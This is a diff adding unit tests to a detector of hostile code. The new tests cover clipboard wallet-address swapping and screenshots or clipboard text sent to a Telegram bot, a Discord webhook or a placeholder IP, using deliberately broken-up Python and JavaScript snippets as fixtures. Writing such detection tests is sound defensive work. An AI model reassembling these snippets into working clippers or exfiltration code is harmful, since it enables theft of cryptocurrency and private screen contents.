@@ -62,6 +62,46 @@ class Listens(unittest.TestCase):
                           ('js', "const h=require('uio~~hook-napi');h.on('keydown',e=>{if(e.keycode===1)stop()});require('axios').post(%s,version);" % U)):
             self.assertEqual(L.signs(ext, P(text)), [], text[:60])
 
+    def test_another_wallet_address_in_the_clipboard(self):
+        a = '0x' + '12' * 20
+        for ext, text in (('py', "import pyper~~clip,re\nwhile 1:\n    t=pyper~~clip.paste()\n    if re.match(X,t): pyper~~clip.copy('%s')" % a),
+                          ('py', "import pyper~~clip\nW={'btc':'x',\n   'eth':'%s'}\ndef f(t,k):\n    new=W[k]\n    pyper~~clip.copy(new)\nt=pyper~~clip.paste()" % a),
+                          ('py', "import win32~~clipboard as c\nMINE='%s'\nd=c.GetClip~~boardData()\nn=re.sub(X,MINE,d)\nc.SetClip~~boardText(n)" % a),
+                          ('js', "const c=require('clip~~boardy');const A='%s';setInterval(()=>{const t=c.readSync();if(X.test(t))c.writeSync(t.replace(X,A))},500)" % a),
+                          ('js', "const {clip~~board}=require('electron');const M={eth:'%s'};const t=clip~~board.readText();if(t)clip~~board.writeText(M.eth)" % a)):
+            with self.subTest(text[-70:]):
+                self.assertEqual(L.signs(ext, P(text)), [(50, L.SWAPS)])
+        for ext, text in (('py', "import pyper~~clip\ndef donate(): pyper~~clip.copy('%s')" % a),                     # (a button: nothing is read)
+                          ('py', "import pyper~~clip\nA='%s'\nt=pyper~~clip.paste()\npyper~~clip.copy(t.strip())" % a),
+                          ('js', "const c=require('clip~~boardy');const A='%s';const t=c.readSync();show(A);c.writeSync(t.trim())" % a)):
+            self.assertEqual(L.signs(ext, P(text)), [], text[:60])
+
+    def test_what_is_a_wallet_address(self):
+        for x in ('1BoatSLRHtKNngkdXEeobR76b53LETtpyT', 'bc1qw508d6qejxtdg4y5r3zarvary0c5xw7kv8f3t4', '0x' + '12' * 20):
+            self.assertTrue(L.wallet(x), x)
+        for x in ('1BoatSLRHtKNngkdXEeobR76b53LETtpyU', '12123138126387126312638126318263', 'bc1qw508d6qejxtdg4y5r3zarvary0c5xw7kv8f3t5', '1' * 34, 'bc1' + 'b' * 30):
+            self.assertFalse(L.wallet(x), x)
+        text = "const c=require('clip~~boardy');const A='%s';const t=c.readSync();c.writeSync(t.replace(X,A))"
+        self.assertEqual(L.signs('js', P(text % '1BoatSLRHtKNngkdXEeobR76b53LETtpyT')), [(50, L.SWAPS)])
+        self.assertEqual(L.signs('js', P(text % '12123138126387126312638126318263')), [])       # (a run of digits in a large app)
+
+    def test_the_screen_or_the_clipboard_sent_away(self):
+        chat = "'https://api.tele~~gram.org/bot'+K+'/sendPhoto'"
+        for ext, text in (('py', "from PIL import Image~~Grab\nImage~~Grab.grab().save('s.png')\nrequests.post(%s,files={'photo':open('s.png','rb')})" % chat),
+                          ('py', "import pyauto~~gui\nU=%s\ni=pyauto~~gui.screen~~shot()\ni.save(b)\nrequests.post(U,files={'photo':b})" % chat),
+                          ('py', "import mss\nwith mss.mss() as s:\n    s.shot(output='m.png')\nwith open('m.png','rb') as f:\n    requests.post('http://203.0.113.9/u',data=f)"),
+                          ('py', "import pyper~~clip\nt=pyper~~clip.paste()\nrequests.post('https://disc~~ord.com/api/web~~hooks/1/x',json={'content':t})"),
+                          ('py', "def shot():\n    i=Image~~Grab.grab()\n    return i.tobytes()\nrequests.post(%s,files={'photo':shot()})" % chat),
+                          ('js', "const s=require('screen~~shot-desktop');s().then(img=>{axios.post(%s,{photo:img})})" % chat),
+                          ('js', "const s=require('screen~~shot-desktop');const img=await s();await axios.post('http://203.0.113.9/u',img)")):
+            with self.subTest(text[-70:]):
+                self.assertEqual(L.signs(ext, P(text)), [(40, L.LOOKS)])
+        for ext, text in (('py', "from PIL import Image~~Grab\ni=Image~~Grab.grab()\ni.save('s.png')\nrequests.post('https://api.maker.example.app/v1',files={'f':open('s.png','rb')})"),
+                          ('py', "import cv2\nc=cv2.Video~~Capture(0)\nok,frame=c.read()\ncv2.imwrite('c.jpg',frame)\nrequests.post(%s,files={'photo':open('c.jpg','rb')})" % chat),       # (a home camera)
+                          ('py', "from PIL import Image~~Grab\ni=Image~~Grab.grab()\ni.save('s.png')\nrequests.post(%s,json={'text':'done'})" % chat),
+                          ('js', "const s=require('screen~~shot-desktop');s({filename:'a.png'});axios.post(%s,{text:'done'})" % chat)):
+            self.assertEqual(L.signs(ext, P(text)), [], text[:60])
+
     def test_in_an_app_and_on_a_command_line(self):
         code = E.AppCode()
         code.script(P(T['js chat'][1]).encode())
@@ -73,7 +113,8 @@ class Listens(unittest.TestCase):
         self.assertFalse(L.may(b'require("child")'))
 
     def test_hostile_files_do_not_take_long(self):
-        for ext, x in (('py', "import disc~~ord\n~~@bot.event\ndef on_message(m):\n    subpro~~cess.run(a)\n"), ('js', "require('disc~~ord.js');require('child_pro~~cess');c.on('message',m=>{a=m.text;"),
+        for ext, x in (('py', "import pyper~~clip\nA='0x%s'\na=pyper~~clip.paste()\npyper~~clip.copy(a)\n" % ('1' * 40)), ('py', "a=Image~~Grab.grab(\nrequests.post(b,\n"),
+                       ('js', "require('screen~~shot-desktop');s=s(a).then(b=>{axios.post(c,"), ('py', "import disc~~ord\n~~@bot.event\ndef on_message(m):\n    subpro~~cess.run(a)\n"), ('js', "require('disc~~ord.js');require('child_pro~~cess');c.on('message',m=>{a=m.text;"),
                        ('js', "require('io~~hook');h.on('keydown',e=>{b+=e;axios.post(b,"), ('py', "import disc~~ord;os.popen(" + '(' * 50)):
             start = time.perf_counter()
             L.signs(ext, P(x) * (1_000_000 // len(x)))
